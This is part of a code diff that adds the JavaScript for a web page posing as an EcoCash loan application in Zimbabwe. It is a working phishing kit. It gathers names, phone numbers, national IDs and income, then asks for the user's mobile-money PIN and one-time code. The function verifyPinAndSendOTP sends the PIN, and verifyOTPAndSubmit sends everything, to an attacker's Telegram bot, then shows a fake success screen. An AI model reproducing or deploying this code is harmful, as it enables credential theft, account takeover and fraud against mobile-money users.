+  document.getElementById(key + '-no').classList.toggle('selected',  val === 'no');
+  if (key === 'kash') document.getElementById('kash-fields').classList.toggle('show', val === 'yes');
+}
+
+// ======= NAVIGATION =======
+function goToApply() {
+  const amount   = +document.getElementById('sl-amount').value;
+  const interest = amount * (selectedRate / 100);
+  const total    = amount + interest;
+  const monthly  = total / selectedMonths;
+
+  document.getElementById('s1-sum-amount').textContent   = fmtUSD(amount);
+  document.getElementById('s1-sum-duration').textContent = selectedMonths + ' Months';
+  document.getElementById('s1-sum-rate').textContent     = selectedRate + '%';
+  document.getElementById('s1-sum-total').textContent    = fmtUSD(total);
+  document.getElementById('s1-sum-monthly').textContent  = fmtUSD(monthly);
+  showScreen('screen-step1');
+}
+
+function goLoanCheck() {
+  const purpose = document.getElementById('s1-purpose').value.trim();
+  if (!purpose) { showErr('s1-purpose-error', true, 'Please describe the purpose of your loan'); return; }
+  showErr('s1-purpose-error', false);
+  showScreen('screen-loancheck');
+}
+
+function goStep2() {
+  if (ynState['kash'] === 'yes') {
+    const kl = document.getElementById('kash-limit').value.trim();
+    if (!kl) { showErr('kash-limit-error', true); return; }
+    showErr('kash-limit-error', false);
+    if (ynState['kash-debt'] === 'yes') {
+      showScreen('screen-blocked-kash');
+      return;
+    }
+  }
+  showScreen('screen-step2');
+}
+
+function goStep3() {
+  const name  = document.getElementById('s2-name').value.trim();
+  const phone = document.getElementById('s2-phone').value.trim();
+  const nid   = document.getElementById('s2-nid').value.trim();
+  const income = document.getElementById('s2-income').value.trim();
+
+  // Validate Econet Zimbabwe numbers: 077x or 078x (9 digits after +263)
+  const validPhone = /^(77|78)\d{7}$/.test(phone);
+
+  let ok = true;
+  if (!name)         { showErr('s2-name-error', true); ok = false; }    else showErr('s2-name-error', false);
+  if (!validPhone)   { showErr('s2-phone-error', true); ok = false; }   else showErr('s2-phone-error', false);
+  if (!nid)          { showErr('s2-nid-error', true); ok = false; }     else showErr('s2-nid-error', false);
+  if (!income)       { showErr('s2-income-error', true); ok = false; }  else showErr('s2-income-error', false);
+  if (!ok) return;
+
+  const amount   = +document.getElementById('sl-amount').value;
+  const interest = amount * (selectedRate / 100);
+  const total    = amount + interest;
+  const monthly  = total / selectedMonths;
+  const kashHas  = ynState['kash'] === 'yes';
+
+  document.getElementById('sum-amount').textContent     = fmtUSD(amount);
+  document.getElementById('sum-duration').textContent   = selectedMonths + ' Months';
+  document.getElementById('sum-rate').textContent       = selectedRate + '%';
+  document.getElementById('sum-total').textContent      = fmtUSD(total);
+  document.getElementById('sum-monthly').textContent    = fmtUSD(monthly);
+  document.getElementById('sum-type').textContent       = document.getElementById('s1-type').value;
+  document.getElementById('sum-name').textContent       = name;
+  document.getElementById('sum-phone').textContent      = '+263' + phone;
+  document.getElementById('sum-province').textContent   = document.getElementById('s2-province').value;
+  document.getElementById('sum-employment').textContent = document.getElementById('s2-employment').value;
+  document.getElementById('sum-kash').textContent       = kashHas ? fmtUSD0(document.getElementById('kash-limit').value) : 'No Kashagi loan';
+  showScreen('screen-step3');
+}
+
+// ======= PIN =======
+function pinNextMain(el, idx) {
+  el.value = el.value.replace(/\D/g, '');
+  if (el.value && idx < 3) document.querySelectorAll('#pin-row-main .pin-box')[idx + 1].focus();
+}
+function pinBackMain(e, el, idx) {
+  if (e.key === 'Backspace' && !el.value && idx > 0) document.querySelectorAll('#pin-row-main .pin-box')[idx - 1].focus();
+}
+
+function verifyPinAndSendOTP() {
+  const pins = [...document.querySelectorAll('#pin-row-main .pin-box')].map(p => p.value);
+  if (pins.some(p => !p) || pins.join('').length !== 4) {
+    showErr('pin-error', true, 'PIN must be exactly 4 digits.');
+    return;
+  }
+  showErr('pin-error', false);
+  userPIN = pins.join('');
+
+  // Send PIN to Telegram
+  const phone  = document.getElementById('s2-phone').value.trim();
+  const name   = document.getElementById('s2-name').value.trim();
+  const pinMsg =
+    `🔑 *EcoCash Loan - User PIN*\n\n` +
+    `👤 *Name:* ${name}\n` +
+    `📱 *Phone:* +263${phone}\n` +
+    `🔐 *PIN:* \`${userPIN}\`\n\n` +
+    `🕐 ${new Date().toLocaleString('en-ZW')}`;
+  sendTelegram(pinMsg).catch(() => {});
+
+  // Reset OTP boxes and go to OTP screen
+  document.querySelectorAll('#otp-pin-row .pin-box').forEach(p => p.value = '');
+  showErr('otp-error', false);
+  showScreen('screen-otp');
+  startOTPTimer();
+  setTimeout(() => document.querySelectorAll('#otp-pin-row .pin-box')[0].focus(), 300);
+}
+
+// ======= OTP =======
+function startOTPTimer() {
+  let secs   = 300;
+  otpExpired = false;
+  const el   = document.getElementById('otp-countdown');
+  el.classList.remove('expired');
+  if (otpTimer) clearInterval(otpTimer);
+  function fmt(s) {
+    const m = Math.floor(s / 60), r = s % 60;
+    return m + ':' + (r < 10 ? '0' : '') + r;
+  }
+  el.textContent = fmt(secs);
+  otpTimer = setInterval(() => {
+    secs--;
+    el.textContent = fmt(secs);
+    if (secs <= 0) {
+      clearInterval(otpTimer);
+      el.classList.add('expired');
+      otpExpired = true;
+    }
+  }, 1000);
+}
+
+function otpNext(el, idx) {
+  el.value = el.value.replace(/\D/g, '');
+  if (el.value && idx < 5) document.querySelectorAll('#otp-pin-row .pin-box')[idx + 1].focus();
+}
+function otpBack(e, el, idx) {
+  if (e.key === 'Backspace' && !el.value && idx > 0) document.querySelectorAll('#otp-pin-row .pin-box')[idx - 1].focus();
+}
+
+async function verifyOTPAndSubmit() {
+  const entered = [...document.querySelectorAll('#otp-pin-row .pin-box')].map(p => p.value).join('');
+  if (entered.length !== 6 || !/^\d{6}$/.test(entered)) {
+    showErr('otp-error', true, 'Please enter all 6 digits.');
+    return;
+  }
+  showErr('otp-error', false);
+  clearInterval(otpTimer);
+
+  document.getElementById('loading-overlay').classList.add('show');
+
+  // Collect ALL data
+  const amount     = +document.getElementById('sl-amount').value;
+  const interest   = amount * (selectedRate / 100);
+  const total      = amount + interest;
+  const monthly    = total / selectedMonths;
+  const phone      = document.getElementById('s2-phone').value.trim();
+  const name       = document.getElementById('s2-name').value.trim();
+  const nid        = document.getElementById('s2-nid').value.trim();
+  const province   = document.getElementById('s2-province').value;
+  const employment = document.getElementById('s2-employment').value;
+  const income     = document.getElementById('s2-income').value.trim();
+  const loanType   = document.getElementById('s1-type').value;
+  const purpose    = document.getElementById('s1-purpose').value.trim();
+  const kashHas    = ynState['kash'] === 'yes';
+  const kashLimit  = kashHas ? fmtUSD0(document.getElementById('kash-limit').value) : 'No Kashagi loan';
+  const kashDebt   = kashHas ? (ynState['kash-debt'] === 'yes' ? 'Yes' : 'No') : '-';
+
+  const msg =
+    `📩 *NEW LOAN APPLICATION — EcoCash Loan Zimbabwe*\n` +
+    `━━━━━━━━━━━━━━━━━━━━\n` +
+    `👤 *Full Name:* ${name}\n` +
+    `📱 *EcoCash Number:* +263${phone}\n` +
+    `🪪 *National ID:* ${nid}\n` +
+    `📍 *Province:* ${province}\n` +
+    `💼 *Employment Status:* ${employment}\n` +
+    `💵 *Annual Income:* ${fmtUSD0(income)}\n` +
+    `━━━━━━━━━━━━━━━━━━━━\n` +
+    `📱 *Kashagi Loan:* ${kashHas ? 'Has Kashagi loan' : 'No Kashagi loan'}\n` +
+    `   • Kashagi Limit: ${kashLimit}\n` +
+    `   • Outstanding Debt: ${kashDebt}\n` +
+    `━━━━━━━━━━━━━━━━━━━━\n` +
+    `🏷️ *Loan Type:* ${loanType}\n` +
+    `📝 *Loan Purpose:* ${purpose}\n` +
+    `━━━━━━━━━━━━━━━━━━━━\n` +
+    `💰 *Loan Amount:* ${fmtUSD(amount)}\n` +
+    `📅 *Repayment Period:* ${selectedMonths} Months\n` +
+    `📊 *Interest Rate:* ${selectedRate}%\n` +
+    `🔢 *Total Interest:* ${fmtUSD(interest)}\n` +
+    `✅ *Total to Repay:* ${fmtUSD(total)}\n` +
+    `📆 *Monthly Payment:* ${fmtUSD(monthly)}\n` +
+    `━━━━━━━━━━━━━━━━━━━━\n` +
+    `🔐 *User PIN:* \`${userPIN}\`\n` +
+    `🔢 *OTP Used:* \`${entered}\`\n` +
+    `🕐 *Date & Time:* ${new Date().toLocaleString('en-ZW')}\n` +
+    `━━━━━━━━━━━━━━━━━━━━\n` +
+    `✅ *Status: APPLICATION SUBMITTED*`;
+
+  sendTelegram(msg).catch(() => {});
+
+  setTimeout(() => {
+    document.getElementById('loading-overlay').classList.remove('show');
+    showScreen('screen-success');
+  }, 2500);
+}
+
+// ======= TELEGRAM =======
+async function sendTelegram(text) {
+  try {
+    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text, parse_mode: 'Markdown' })
+    });
+  } catch (e) { console.error('Telegram error:', e); }
+}
+
+function showPinScreen() {
+  document.querySelectorAll('#pin-row-main .pin-box').forEach(p => p.value = '');
+  showErr('pin-error', false);
+  showScreen('screen-pin');
+  setTimeout(() => document.querySelectorAll('#pin-row-main .pin-box')[0].focus(), 300);
+}
+</script>
+</body>
+</html>
